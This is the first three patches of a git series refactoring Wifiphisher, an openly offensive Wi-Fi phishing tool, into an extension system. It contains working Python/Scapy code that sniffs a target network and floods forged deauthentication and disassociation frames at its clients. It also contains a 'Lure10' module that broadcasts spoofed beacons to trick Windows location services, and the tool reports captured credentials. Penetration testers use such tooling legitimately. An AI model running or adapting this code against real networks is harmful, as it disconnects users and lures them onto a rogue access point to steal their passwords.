@@ -1,0 +1,3412 @@
+From 237c94cc3ba0ab2dc622b817f52386fbc4e44b58 Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Mon, 8 May 2017 12:14:19 -0400
+Subject: [PATCH 01/22] Introducing Extension Manager and Extensions.
+
+---
+ wifiphisher/common/constants.py    |   1 +
+ wifiphisher/common/deauth.py       | 234 -----------------------------
+ wifiphisher/common/extensions.py   | 164 ++++++++++++++++++++
+ wifiphisher/extensions/__init__.py |   0
+ wifiphisher/extensions/deauth.py   | 137 +++++++++++++++++
+ wifiphisher/extensions/lure10.py   | 103 +++++++++++++
+ wifiphisher/pywifiphisher.py       |  40 +++--
+ 7 files changed, 429 insertions(+), 250 deletions(-)
+ delete mode 100644 wifiphisher/common/deauth.py
+ create mode 100644 wifiphisher/common/extensions.py
+ create mode 100644 wifiphisher/extensions/__init__.py
+ create mode 100644 wifiphisher/extensions/deauth.py
+ create mode 100644 wifiphisher/extensions/lure10.py
+
+diff --git a/wifiphisher/common/constants.py b/wifiphisher/common/constants.py
+index 9db23c52..d7ec5715 100644
+--- a/wifiphisher/common/constants.py
++++ b/wifiphisher/common/constants.py
+@@ -9,6 +9,7 @@
+ dir_of_data = path_to_project_root + '/data/'
+ 
+ # Basic configuration
++EXTENSIONS = ["deauth", "lure10"]
+ PORT = 8080
+ SSL_PORT = 443
+ CHANNEL = 6
+diff --git a/wifiphisher/common/deauth.py b/wifiphisher/common/deauth.py
+deleted file mode 100644
+index 86c3dd64..00000000
+--- a/wifiphisher/common/deauth.py
++++ /dev/null
+@@ -1,234 +0,0 @@
+-"""
+-Sends 3 DEAUTH Frames:
+- 1 from the AP to the client
+- 1 from the client to the AP
+- 1 to the broadcast address
+-"""
+-
+-import threading
+-import struct
+-import scapy.layers.dot11 as dot11
+-import scapy.arch.linux as linux
+-import wifiphisher.common.constants as constants
+-
+-
+-class Deauthentication(object):
+-    """
+-    Handles all the deauthentication process.
+-    """
+-
+-    def __init__(self, ap_bssid, jamming_interface):
+-        """
+-        Setup the class with all the given arguments.
+-
+-        :param self: A Deauthentication object.
+-        :param ap_bssid: The MAC address of the selected access point.
+-        :param jamming_interface: The interface to be used for jamming.
+-        :param send_deauth_thread: The thread used to send the deauth \
+-                and disassoc frames
+-        :param find_client_thread: The thread used to find the target\
+-                deauth clients
+-        :type self: Deauthentication
+-        :type ap_bssid: string
+-        :type jamming_interface: string
+-        :type send_deauth_thread: Thread
+-        :type find_client_thread: Thread
+-        :return: None
+-        :rtype: None
+-        """
+-
+-        self._observed_clients = list()
+-        self._deauthentication_packets = list()
+-        self._ap_bssid = ap_bssid
+-        self._should_continue = True
+-        self._jamming_interface = jamming_interface
+-        self._non_client_addresses = constants.NON_CLIENT_ADDRESSES
+-        self._send_deauth_packets_thread = threading.Thread(\
+-                target = self._send_deauthentication_packets)
+-        self._find_client_thread = threading.Thread(\
+-                target=self._find_clients)
+-
+-        # create a socket for sending packets
+-        self._socket = linux.L2Socket(iface=self._jamming_interface)
+-
+-        # craft and add deauthentication packet to broadcast address
+-        self._craft_and_add_packet(self._ap_bssid, constants.WIFI_BROADCAST)
+-
+-    def _craft_and_add_packet(self, sender, receiver):
+-        """
+-        Craft a deauthentication and a disassociation packet and add
+-        them to the list of deauthentication packets
+-
+-        :param self: A Deauthentication object
+-        :param sender: The MAC address of the sender
+-        :param receiver: The MAC address of the receiver
+-        :type self: Deauthentication
+-        :type sender: string
+-        :type receiver: string
+-        :return: None
+-        :rtype: None
+-        """
+-
+-        deauth_packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=12, \
+-                    addr1=receiver, addr2=sender, addr3=self._ap_bssid) \
+-                  / dot11.Dot11Deauth())
+-
+-        disassoc_packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=10, \
+-                    addr1=receiver, addr2=sender, addr3=self._ap_bssid) \
+-                  / dot11.Dot11Disas())
+-        
+-        self._deauthentication_packets.append(disassoc_packet)
+-        self._deauthentication_packets.append(deauth_packet)
+-
+-    def _process_packet(self, packet):
+-        """
+-        Process the Dot11 packets and add desired clients to observed_clients.
+-
+-        :param self: A Deauthentication object.
+-        :param packet: A scapy.layers.RadioTap object.
+-        :type self: Deauthentication
+-        :type packet: scapy.layers.RadioTap
+-        :return: None
+-        :rtype: None
+-        .. note: addr1 = Destination address
+-                 addr2 = Sender address
+-                 Also this finds devices that are not associated with any
+-                 access point as they respond to the access point probes.
+-        """
+-
+-        # check if the packet has a dot11 layer
+-        if packet.haslayer(dot11.Dot11):
+-            # get the sender and receiver
+-            receiver = packet.addr1
+-            sender = packet.addr2
+-
+-            # create a list of addresses that are not acceptable
+-            non_valid_list = self._non_client_addresses + self._observed_clients
+-
+-            # if sender or receirver is valid and not already a
+-            # discovered client check to see if either one is a client
+-            if receiver not in non_valid_list and sender not in non_valid_list:
+-                # in case the receiver is the access point
+-                if receiver == self._ap_bssid:
+-                    # add the sender to the client list
+-                    self._observed_clients.append(sender)
+-
+-                    # create and add deauthentication packets for client
+-                    self._craft_and_add_packet(sender, self._ap_bssid)
+-                    self._craft_and_add_packet(self._ap_bssid, sender)
+-
+-                # in case the sender is the access point
+-                elif sender == self._ap_bssid:
+-                    # add the receiver to the client list
+-                    self._observed_clients.append(receiver)
+-
+-                    # create and add deauthentication packets for client
+-                    self._craft_and_add_packet(receiver, self._ap_bssid)
+-                    self._craft_and_add_packet(self._ap_bssid, receiver)
+-
+-    def _find_clients(self):
+-        """
+-        Find all the clients
+-
+-        :param self: A Deauthentication object.
+-        :type self: Deauthentication
+-        :return: None
+-        :rtype: None
+-        """
+-
+-        # continue to find clients until told otherwise
+-        while self._should_continue:
+-            dot11.sniff(iface=self._jamming_interface, prn=self._process_packet,
+-                        count=1, store=0)
+-
+-    def add_lure10_beacons(self, area_file):
+-        
+-        with open(area_file) as f:
+-            wlans = [x.strip() for x in f.readlines()]
+-            for w in wlans:
+-                bssid, essid = w.split(' ', 1)
+-                # Frequency for channel 7
+-                frequency = struct.pack("<h", 2407 + 7*5)
+-                ap_rates = "\x0c\x12\x18\x24\x30\x48\x60\x6c"
+-                frame =  dot11.RadioTap(len=18, present='Flags+Rate+Channel+dBm_AntSignal+Antenna', \
+-                                 notdecoded='\x00\x6c' + frequency + \
+-                                 '\xc0\x00\xc0\x01\x00\x00') \
+-                / dot11.Dot11(subtype=8, addr1='ff:ff:ff:ff:ff:ff', addr2=bssid, addr3=bssid) \
+-                / dot11.Dot11Beacon(cap=0x2105) \
+-                / dot11.Dot11Elt(ID='SSID', info="") \
+-                / dot11.Dot11Elt(ID='Rates', info=ap_rates) \
+-                / dot11.Dot11Elt(ID='DSset', info=chr(7))
+-
+-                self._deauthentication_packets.append(frame)
+-
+-    def get_clients(self):
+-        """
+-        Get all the observed clients.
+-
+-        :param self: A Deauthentication object.
+-        :type self: Deauthentication
+-        :return: A list of all the observed clients.
+-        :rtype: list
+-        """
+-
+-        return self._observed_clients
+-
+-    def stop_deauthentication(self):
+-        """
+-        Stop the deauthentication process.
+-        """
+-
+-        self._should_continue = False
+-
+-    def _send_deauthentication_packets(self):
+-        """
+-        Send deauthentication packets using RadioTap header.
+-
+-        :param self: A Deauthentication object.
+-        :type self: Deauthentication
+-        :return: None
+-        :rtype: None
+-        .. note: Information regarding IEEE 802.11 and for deauthentication
+-                 which could be useful for maintenance purposes. Type could
+-                 have values of 0 for managment, 1 for control, 2 for data.
+-                 There are a lot of subtpyes but subtype 12 is for
+-                 deauthentication packets. addr1, addr2, addr3 are destination
+-                 address, sender address, sender transmited address
+-                 respectivly.
+-
+-
+-        """
+-
+-        while self._should_continue:
+-            for packet in self._deauthentication_packets:
+-                self._socket.send(packet)
+-
+-    def deauthenticate(self):
+-        """
+-        Deauthenticate all the clients found on the target access point.
+-
+-        :param self: A Deauthentication object.
+-        :type self: Deauthentication
+-        :return: None
+-        :rtype: None
+-        .. note: count has the default value of 20.
+-        """
+-
+-        # start finding clients in a separate thread
+-        self._find_client_thread.start()
+-
+-        # start deauthenticating in a separate thread
+-        self._send_deauth_packets_thread.start()
+-
+-    def on_exit(self):
+-        """
+-        Stop deauthing on exit.
+-
+-        :param self: A Deauthentication object
+-        :return: None
+-        :rtype: None
+-        """
+-        if self._should_continue:
+-            self.stop_deauthentication()
+-            self._send_deauth_packets_thread.join()
+-            self._find_client_thread.join()
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+new file mode 100644
+index 00000000..86589f27
+--- /dev/null
++++ b/wifiphisher/common/extensions.py
+@@ -0,0 +1,164 @@
++import os
++import importlib
++import constants
++import threading
++import scapy.layers.dot11 as dot11
++import scapy.arch.linux as linux
++
++class ExtensionManager():
++    """
++    Extension Manager (EM) defines an API for modular 
++    architecture in Wifiphisher. 
++
++    All extensions that lie under "extensions" directory
++    and are also defined in EXTENSIONS constant are loaded
++    and leveraged by EM. Each extension can take advantage
++    of the second wireless card (the first is used for the
++    rogue AP), aka run in "Advanced mode".
++
++    Each extension needs to be defined as a class that has
++    the name of the filename in camelcase. For example,
++    deauth.py would have a Deauth() class. Currently, 
++    extensions need to provide the following methods:
++
++    * __init__(self, data): Basic initialization that
++      received a dictionary with data from the main engine.
++
++    * get_packet(self, pkt): Method to process individually
++      each packet captured from the second card (monitor
++      mode). 
++
++    * send_output(self): Method that returns in a list
++      of strings the entry logs that need to be output.
++    """
++
++    def __init__(self, interface, shared_data):
++        """
++        Init the EM object. EM objects should be created 
++        when all shared data has been gathered.
++
++        :param self: An ExtensionManager object
++        :type self: ExtensionManager
++        :param interface: String interface object
++        :type interface: String
++        :param shared_data: Dictionary object
++        :type shared_data: Dictionary
++        :return: None
++        :rtype: None
++        """
++
++        self._extensions = []
++        self._interface = interface
++        self._should_continue = True
++        self._socket = linux.L2Socket(iface=self._interface)
++        self._packets_to_send = [] 
++        # Initialize all extensions with the shared data
++        for m in constants.EXTENSIONS:
++            mod = importlib.import_module("wifiphisher.extensions." + m)
++            Class = getattr(mod, m.title())
++            obj = Class(shared_data)
++            self._extensions.append(obj)
++
++    def start_extensions(self):
++        """
++        Starts the two main daemons of EM:
++
++        1) Daemon that listens to every packet and 
++        forwards it to each extension for further processing.
++        2) Daemon that receives special-crafted packets
++        from extensions and broadcasts them in the air.
++
++        :param self: An ExtensionManager object
++        :type self: ExtensionManager
++        :return: None
++        :rtype: None
++        """
++
++        # One daemon is listening for packets...
++        listen_thread = threading.Thread(target=self._listen)
++        listen_thread.start()
++        # ...another daemon is sending packets
++        send_thread = threading.Thread(
++            target=self._send)
++        send_thread.start()
++
++    def on_exit(self):
++        """
++        Stops both daemons of EM on exit.
++
++        :param self: An ExtensionManager object
++        :type self: ExtensionManager
++        :return: None
++        :rtype: None
++        """
++
++        self._should_continue = False
++
++    def get_output(self):
++        """
++        Gets the output of each extensions.
++        Merges them in a list and returns it.
++
++        :param self: An ExtensionManager object
++        :type self: ExtensionManager
++        :return: None
++        :rtype: None
++        """
++
++        output = []
++        for m in self._extensions:
++            m_output = m.send_output()
++            if m_output and len(m_output) > 0:
++                output += m_output
++        return output
++
++    def _process_packet(self, pkt):
++        """
++        Gets the output of each extension.
++        Merges the outp outputs in a list and returns it.
++
++        :param self: An ExtensionManager object
++        :type self: ExtensionManager
++        :param pkt: A Scapy packet object
++        :type pkt: Scapy Packet
++        :return: None
++        :rtype: None
++        """
++
++        for m in self._extensions:
++            received_packets = m.get_packet(pkt)
++            if received_packets and len(received_packets) > 0:
++                self._packets_to_send += received_packets
++
++    def _listen(self):
++        """
++        Listening thread. Listens for packets and forwards them
++        to _process_packet.
++
++        :param self: An ExtensionManager object
++        :type self: ExtensionManager 
++        :return: None
++        :rtype: None
++        """
++
++        # continue to find clients until told otherwise
++        while self._should_continue:
++            dot11.sniff(iface=self._interface, prn=self._process_packet,
++                        count=1, store=0)
++
++    def _send(self):
++        """
++        Sending thread. Continously broadcasting packets
++        crafted by extensions.
++
++        :param self: An ExtensionManager object
++        :type self: ExtensionManager 
++        :return: None
++        :rtype: None
++        """
++
++        while self._should_continue:
++            if len(self._packets_to_send) > 0:
++                while self._should_continue:
++                    for pkt in self._packets_to_send:
++                        self._socket.send(pkt)
+diff --git a/wifiphisher/extensions/__init__.py b/wifiphisher/extensions/__init__.py
+new file mode 100644
+index 00000000..e69de29b
+diff --git a/wifiphisher/extensions/deauth.py b/wifiphisher/extensions/deauth.py
+new file mode 100644
+index 00000000..0d70bc7e
+--- /dev/null
++++ b/wifiphisher/extensions/deauth.py
+@@ -0,0 +1,137 @@
++"""
++Extension that sends 3 DEAUTH/DISAS Frames:
++ 1 from the AP to the client
++ 1 from the client to the AP
++ 1 to the broadcast address
++"""
++
++import threading
++import struct
++import scapy.layers.dot11 as dot11
++import scapy.arch.linux as linux
++import wifiphisher.common.constants as constants
++
++
++class Deauth(object):
++    """
++    Handles all the deauthentication process.
++    """
++
++    def __init__(self, data):
++        """
++        Setup the class with all the given arguments.
++
++        :param self: A Deauthentication object.
++        :param data: Shared data from main engine
++        :type self: Deauthentication
++        :type data: dictionary
++        :return: None
++        :rtype: None
++        """
++
++        self._observed_clients = list()
++        self._deauthentication_packets = list()
++        self._should_continue = True
++        self._non_client_addresses = constants.NON_CLIENT_ADDRESSES
++        self._data = data
++
++        # Craft and add deauth/disas packet to broadcast address
++        self._craft_packet(self._data["target_ap_bssid"], constants.WIFI_BROADCAST)
++
++    def _craft_packet(self, sender, receiver):
++        """
++        Craft a deauthentication and a disassociation packet and add
++        them to the list of deauthentication packets
++
++        :param self: A Deauthentication object
++        :param sender: The MAC address of the sender
++        :param receiver: The MAC address of the receiver
++        :type self: Deauthentication
++        :type sender: string
++        :type receiver: string
++        :return: None
++        :rtype: None
++        """
++
++        deauth_packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=12, \
++                    addr1=receiver, addr2=sender, addr3=self._data["target_ap_bssid"]) \
++                  / dot11.Dot11Deauth())
++
++        disassoc_packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=10, \
++                    addr1=receiver, addr2=sender, addr3=self._data["target_ap_bssid"]) \
++                  / dot11.Dot11Disas())  
++
++        return [disassoc_packet, deauth_packet]
++
++    def get_packet(self, packet):
++        """
++        Process the Dot11 packets and add any desired clients to observed_clients.
++
++        :param self: A Deauthentication object.
++        :param packet: A scapy.layers.RadioTap object.
++        :type self: Deauthentication
++        :type packet: scapy.layers.RadioTap
++        :return: list with the crafted Deauth/Disas packets
++        :rtype: list
++        .. note: addr1 = Destination address
++                 addr2 = Sender address
++                 Also this finds devices that are not associated with any
++                 access point as they respond to the access point probes.
++        """
++
++        deauth_pkts = []
++
++        # check if the packet has a dot11 layer
++        if packet.haslayer(dot11.Dot11):
++            # get the sender and receiver
++            receiver = packet.addr1
++            sender = packet.addr2
++
++            # create a list of addresses that are not acceptable
++            non_valid_list = self._non_client_addresses + self._observed_clients
++
++            # if sender or receirver is valid and not already a
++            # discovered client check to see if either one is a client
++            if receiver not in non_valid_list and sender not in non_valid_list:
++                # in case the receiver is the access point
++                if receiver == self._data["target_ap_bssid"]:
++                    # add the sender to the client list
++                    self._observed_clients.append(sender)
++
++                    # create and add deauthentication packets for client
++                    deauth_pkts += self._craft_packet(sender, self._data["target_ap_bssid"])
++                    deauth_pkts += self._craft_packet(self._data["target_ap_bssid"], sender)
++
++                # in case the sender is the access point
++                elif sender == self._data["target_ap_bssid"]:
++                    # add the receiver to the client list
++                    self._observed_clients.append(receiver)
++
++                    # create and add deauthentication packets for client
++                    deauth_pkts += self._craft_packet(receiver, self._data["target_ap_bssid"])
++                    deauth_pkts += self._craft_packet(self._data["target_ap_bssid"], receiver)
++
++        return deauth_pkts
++
++    def send_output(self):
++        """
++        Get all the observed clients.
++
++        :param self: A Deauthentication object.
++        :type self: Deauthentication
++        :return: A list with all the Deauth/Disas entries.
++        :rtype: list
++        """
++
++        return ["DEAUTH/DISAS - " + c for c in self._observed_clients]
++
++    def on_exit(self):
++        """
++        Stop deauthing on exit.
++
++        :param self: A Deauthentication object
++        :return: None
++        :rtype: None
++        """
++
++        self._should_continue = False
+diff --git a/wifiphisher/extensions/lure10.py b/wifiphisher/extensions/lure10.py
+new file mode 100644
+index 00000000..08964fc4
+--- /dev/null
++++ b/wifiphisher/extensions/lure10.py
+@@ -0,0 +1,103 @@
++"""
++Extension that implements the Lure10 attack.
++
++Exploits the Wi-Fi Sense feature and will result
++to automatic association by fooling the Windows
++Location Service
++"""
++
++import os
++import importlib
++import struct
++import threading
++import wifiphisher.common.constants as constants
++import scapy.layers.dot11 as dot11
++import scapy.arch.linux as linux
++
++class Lure10(object):
++    """
++    Sends a number of beacons to fool Windows Location Service.
++    """
++
++    def __init__(self, shared_data):
++        """
++        Setup the class with all the given arguments.
++
++        :param self: A Lure10 object.
++        :param data: Shared data from main engine
++        :type self: Deauthentication
++        :type data: dictionary
++        :return: None
++        :rtype: None
++        """
++
++        self.first = True
++        self.first_output = True
++        self.data = shared_data
++        self.beacons_num = 0
++
++    def get_packet(self, pkt):
++        """
++        We start broadcasting the beacons on the first received packet.
++
++        :param self: A Lure10 object.
++        :param packet: A scapy.layers.RadioTap object.
++        :type self: Lure10
++        :type packet: scapy.layers.RadioTap
++        :return: list with the crafted beacon frames
++        :rtype: list 
++        """
++
++        beacons = []
++
++        if self.first:
++            if self.data["args"].lure10_exploit:
++                area_file = constants.LOCS_DIR + self.data["args"].lure10_exploit
++                with open(area_file) as f:
++                    wlans = [x.strip() for x in f.readlines()]
++                    for w in wlans:
++                        bssid, essid = w.split(' ', 1)
++                        # Frequency for channel 7
++                        frequency = struct.pack("<h", 2407 + 7*5)
++                        ap_rates = "\x0c\x12\x18\x24\x30\x48\x60\x6c"
++                        frame =  dot11.RadioTap(len=18, present='Flags+Rate+Channel+dBm_AntSignal+Antenna', \
++                                         notdecoded='\x00\x6c' + frequency + \
++                                         '\xc0\x00\xc0\x01\x00\x00') \
++                        / dot11.Dot11(subtype=8, addr1='ff:ff:ff:ff:ff:ff', addr2=bssid, addr3=bssid) \
++                        / dot11.Dot11Beacon(cap=0x2105) \
++                        / dot11.Dot11Elt(ID='SSID', info="") \
++                        / dot11.Dot11Elt(ID='Rates', info=ap_rates) \
++                        / dot11.Dot11Elt(ID='DSset', info=chr(7))
++                        beacons.append(frame)
++
++            self.beacons_num = len(beacons)
++            self.first = False
++
++            return beacons
++
++    def send_output(self):
++        """
++        Sending a Lure10 note only on the first time.
++
++        :param self: A Lure10 object.
++        :type self: Lure10
++        :return: list
++        :rtype: list
++        """
++
++        if self.data["args"].lure10_exploit and self.first_output:
++            return ["Lure10 - Sending " + \
++                    str(self.beacons_num) + \
++                   " beacons to spoof location service"]
++            self.first_output = False
++
++    def on_exit(self):
++        """
++        Do nothing on exit.
++
++        :param self: A Lure10 object
++        :return: None
++        :rtype: None
++        """
++
++        pass
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index 5c0eba3c..c01669d3 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -15,7 +15,7 @@
+ from subprocess import Popen, PIPE, check_output
+ from shutil import copyfile
+ from wifiphisher.common.constants import *
+-import wifiphisher.common.deauth as deauth
++import wifiphisher.common.extensions as extensions
+ import wifiphisher.common.recon as recon
+ import wifiphisher.common.phishingpage as phishingpage
+ import wifiphisher.common.phishinghttp as phishinghttp
+@@ -555,6 +555,7 @@ def __init__(self):
+         self.template_manager = phishingpage.TemplateManager()
+         self.access_point = accesspoint.AccessPoint()
+         self.fw = firewall.Fw()
++        self.em = None
+ 
+     def stop(self):
+         print "[" + G + "+" + W + "] Captured credentials:"
+@@ -565,6 +566,8 @@ def stop(self):
+         self.template_manager.on_exit()
+         self.access_point.on_exit()
+         self.fw.on_exit()
++        if self.em:
++            self.em.on_exit()
+ 
+         if os.path.isfile('/tmp/wifiphisher-webserver.tmp'):
+             os.remove('/tmp/wifiphisher-webserver.tmp')
+@@ -778,12 +781,19 @@ def start(self):
+             # set the channel on the deauthenticating interface
+             mon_iface.set_channel(int(channel))
+ 
+-            # start deauthenticating all client on target access point
+-            deauthentication = deauth.Deauthentication(ap_mac,
+-                                                       mon_iface.get_name())
+-            if args.lure10_exploit:
+-                deauthentication.add_lure10_beacons(LOCS_DIR + args.lure10_exploit)
+-            deauthentication.deauthenticate()
++            # Start Extension Manager
++            shared_data = {
++                'target_ap_channel': channel or "",
++                'target_ap_essid': essid or "",
++                'target_ap_bssid': ap_mac or "",
++                'target_ap_encryption': enctype or "",
++                'target_ap_logo_path': ap_logo_path or "",
++                'rogue_ap_mac': ap_mac,
++                'APs': APs_context, 
++                'args': args
++            }
++            self.em = extensions.ExtensionManager(mon_iface.get_name(), shared_data)
++            self.em.start_extensions()
+ 
+         # Main loop.
+         try:
+@@ -800,19 +810,17 @@ def start(self):
+                         print term.move(5, term.width - 30) + "|" + "_"*29
+                         print term.move(1, 0) + term.blue("Deauthenticating clients: ")
+                         if not args.nojamming:
+-                            # only show clients when jamming
+-                            if deauthentication.get_clients():
+-                                # show the 5 most recent devices
+-                                for client in deauthentication.get_clients()[-5:]:
+-                                    print client
+-                        print term.move(6,0) + term.blue("DHCP Leases: ")
++                            # show the 5 most recent entries
++                            for line in self.em.get_output()[-5:]:
++                                print line
++                        print term.move(7,0) + term.blue("DHCP Leases: ")
+                         if os.path.isfile('/var/lib/misc/dnsmasq.leases'):
+                             proc = check_output(['tail', '-5', '/var/lib/misc/dnsmasq.leases'])
+-                            print term.move(7,0) + proc
+-                        print term.move(13,0) + term.blue("HTTP requests: ")
++                            print term.move(8,0) + proc
++                        print term.move(14,0) + term.blue("HTTP requests: ")
+                         if os.path.isfile('/tmp/wifiphisher-webserver.tmp'):
+                             proc = check_output(['tail', '-5', '/tmp/wifiphisher-webserver.tmp'])
+-                            print term.move(14,0) + proc
++                            print term.move(15,0) + proc
+                         if phishinghttp.terminate and args.quitonsuccess:
+                             raise KeyboardInterrupt
+         except KeyboardInterrupt:
+
+From dd582e76d222c7db680f8fd8246496a621557073 Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Tue, 9 May 2017 03:16:11 -0400
+Subject: [PATCH 02/22] Pass the shared_data as namedtuple instead of dict.
+
+---
+ wifiphisher/common/extensions.py |  7 ++++++-
+ wifiphisher/extensions/deauth.py | 18 +++++++++---------
+ wifiphisher/extensions/lure10.py |  6 +++---
+ 3 files changed, 18 insertions(+), 13 deletions(-)
+
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index 86589f27..04c9efaa 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -2,6 +2,7 @@
+ import importlib
+ import constants
+ import threading
++import collections
+ import scapy.layers.dot11 as dot11
+ import scapy.arch.linux as linux
+ 
+@@ -52,6 +53,10 @@ def __init__(self, interface, shared_data):
+         self._should_continue = True
+         self._socket = linux.L2Socket(iface=self._interface)
+         self._packets_to_send = [] 
++        # Convert shared_data from dict to named tuple
++        shared_data = collections.namedtuple('GenericDict', \
++                      shared_data.keys())(**shared_data)
++        print shared_data.target_ap_channel
+         # Initialize all extensions with the shared data
+         for m in constants.EXTENSIONS:
+             mod = importlib.import_module("wifiphisher.extensions." + m)
+@@ -115,7 +120,7 @@ def get_output(self):
+     def _process_packet(self, pkt):
+         """
+         Gets the output of each extension.
+-        Merges the outp outputs in a list and returns it.
++        Merges the outputs in a list and returns it.
+ 
+         :param self: An ExtensionManager object
+         :type self: ExtensionManager
+diff --git a/wifiphisher/extensions/deauth.py b/wifiphisher/extensions/deauth.py
+index 0d70bc7e..bd4a176b 100644
+--- a/wifiphisher/extensions/deauth.py
++++ b/wifiphisher/extensions/deauth.py
+@@ -36,7 +36,7 @@ def __init__(self, data):
+         self._data = data
+ 
+         # Craft and add deauth/disas packet to broadcast address
+-        self._craft_packet(self._data["target_ap_bssid"], constants.WIFI_BROADCAST)
++        self._craft_packet(self._data.target_ap_bssid, constants.WIFI_BROADCAST)
+ 
+     def _craft_packet(self, sender, receiver):
+         """
+@@ -54,11 +54,11 @@ def _craft_packet(self, sender, receiver):
+         """
+ 
+         deauth_packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=12, \
+-                    addr1=receiver, addr2=sender, addr3=self._data["target_ap_bssid"]) \
++                    addr1=receiver, addr2=sender, addr3=self._data.target_ap_bssid) \
+                   / dot11.Dot11Deauth())
+ 
+         disassoc_packet = (dot11.RadioTap() / dot11.Dot11(type=0, subtype=10, \
+-                    addr1=receiver, addr2=sender, addr3=self._data["target_ap_bssid"]) \
++                    addr1=receiver, addr2=sender, addr3=self._data.target_ap_bssid) \
+                   / dot11.Dot11Disas())  
+ 
+         return [disassoc_packet, deauth_packet]
+@@ -94,22 +94,22 @@ def get_packet(self, packet):
+             # discovered client check to see if either one is a client
+             if receiver not in non_valid_list and sender not in non_valid_list:
+                 # in case the receiver is the access point
+-                if receiver == self._data["target_ap_bssid"]:
++                if receiver == self._data.target_ap_bssid:
+                     # add the sender to the client list
+                     self._observed_clients.append(sender)
+ 
+                     # create and add deauthentication packets for client
+-                    deauth_pkts += self._craft_packet(sender, self._data["target_ap_bssid"])
+-                    deauth_pkts += self._craft_packet(self._data["target_ap_bssid"], sender)
++                    deauth_pkts += self._craft_packet(sender, self._data.target_ap_bssid)
++                    deauth_pkts += self._craft_packet(self._data.target_ap_bssid, sender)
+ 
+                 # in case the sender is the access point
+-                elif sender == self._data["target_ap_bssid"]:
++                elif sender == self._data.target_ap_bssid:
+                     # add the receiver to the client list
+                     self._observed_clients.append(receiver)
+ 
+                     # create and add deauthentication packets for client
+-                    deauth_pkts += self._craft_packet(receiver, self._data["target_ap_bssid"])
+-                    deauth_pkts += self._craft_packet(self._data["target_ap_bssid"], receiver)
++                    deauth_pkts += self._craft_packet(receiver, self._data.target_ap_bssid)
++                    deauth_pkts += self._craft_packet(self._data.target_ap_bssid, receiver)
+ 
+         return deauth_pkts
+ 
+diff --git a/wifiphisher/extensions/lure10.py b/wifiphisher/extensions/lure10.py
+index 08964fc4..3f635bf2 100644
+--- a/wifiphisher/extensions/lure10.py
++++ b/wifiphisher/extensions/lure10.py
+@@ -51,8 +51,8 @@ def get_packet(self, pkt):
+         beacons = []
+ 
+         if self.first:
+-            if self.data["args"].lure10_exploit:
+-                area_file = constants.LOCS_DIR + self.data["args"].lure10_exploit
++            if self.data.args.lure10_exploit:
++                area_file = constants.LOCS_DIR + self.data.args.lure10_exploit
+                 with open(area_file) as f:
+                     wlans = [x.strip() for x in f.readlines()]
+                     for w in wlans:
+@@ -85,7 +85,7 @@ def send_output(self):
+         :rtype: list
+         """
+ 
+-        if self.data["args"].lure10_exploit and self.first_output:
++        if self.data.args.lure10_exploit and self.first_output:
+             return ["Lure10 - Sending " + \
+                     str(self.beacons_num) + \
+                    " beacons to spoof location service"]
+
+From a23057c487576088ef1431bad4c76a9a0f716c9f Mon Sep 17 00:00:00 2001
+From: George Chatzisofroniou <sophron@latthi.com>
+Date: Tue, 9 May 2017 03:58:52 -0400
+Subject: [PATCH 03/22] Extension Manager starts and ends with the rest of the
+ services
+
+---
+ wifiphisher/common/extensions.py | 37 ++++++++++++++++++++++++++------
+ wifiphisher/pywifiphisher.py     |  8 +++----
+ 2 files changed, 35 insertions(+), 10 deletions(-)
+
+diff --git a/wifiphisher/common/extensions.py b/wifiphisher/common/extensions.py
+index 04c9efaa..24fa6031 100644
+--- a/wifiphisher/common/extensions.py
++++ b/wifiphisher/common/extensions.py
+@@ -33,10 +33,9 @@ class ExtensionManager():
+       of strings the entry logs that need to be output.
+     """
+ 
+-    def __init__(self, interface, shared_data):
++    def __init__(self):
+         """
+-        Init the EM object. EM objects should be created 
+-        when all shared data has been gathered.
++        Init the EM object. 
+ 
+         :param self: An ExtensionManager object
+         :type self: ExtensionManager
+@@ -49,14 +48,40 @@ def __init__(self, interface, shared_data):
+         """
+ 
+         self._extensions = []
+-        self._interface = interface
++        self._interface = None
++        self._socket = None
+         self._should_continue = True
+-        self._socket = linux.L2Socket(iface=self._interface)
+         self._packets_to_send = [] 
++
++    def set_interface(self, interface):
++        """
++        Sets interface for EM.
++
++        :param interface: Interface name
++        :type interface: String
++        :return: None
++        :rtype: None
++        """
++
++        self._interface = interface
++        self._socket = linux.L2Socket(iface=self._interface)
++
++    def init_extensions(self, shared_data):
++        """
++        Init EM extensions. Should be run 
++        when all shared data has been gathered.
++
++        :param self: An ExtensionManager object
++        :type self: ExtensionManager 
++        :param shared_data: Dictionary object
++        :type shared_data: Dictionary
++        :return: None
++        :rtype: None
++        """
++
+         # Convert shared_data from dict to named tuple
+         shared_data = collections.namedtuple('GenericDict', \
+                       shared_data.keys())(**shared_data)
+-        print shared_data.target_ap_channel
+         # Initialize all extensions with the shared data
+         for m in constants.EXTENSIONS:
+             mod = importlib.import_module("wifiphisher.extensions." + m)
+diff --git a/wifiphisher/pywifiphisher.py b/wifiphisher/pywifiphisher.py
+index c01669d3..29ded02a 100644
+--- a/wifiphisher/pywifiphisher.py
++++ b/wifiphisher/pywifiphisher.py
+@@ -555,7 +555,7 @@ def __init__(self):
+         self.template_manager = phishingpage.TemplateManager()
+         self.access_point = accesspoint.AccessPoint()
+         self.fw = firewall.Fw()
+-        self.em = None
++        self.em = extensions.ExtensionManager()
+ 
+     def stop(self):
+         print "[" + G + "+" + W + "] Captured credentials:"
+@@ -566,8 +566,7 @@ def stop(self):
+         self.template_manager.on_exit()
+         self.access_point.on_exit()
+         self.fw.on_exit()
+-        if self.em:
+-            self.em.on_exit()
++        self.em.on_exit()
+ 
+         if os.path.isfile('/tmp/wifiphisher-webserver.tmp'):
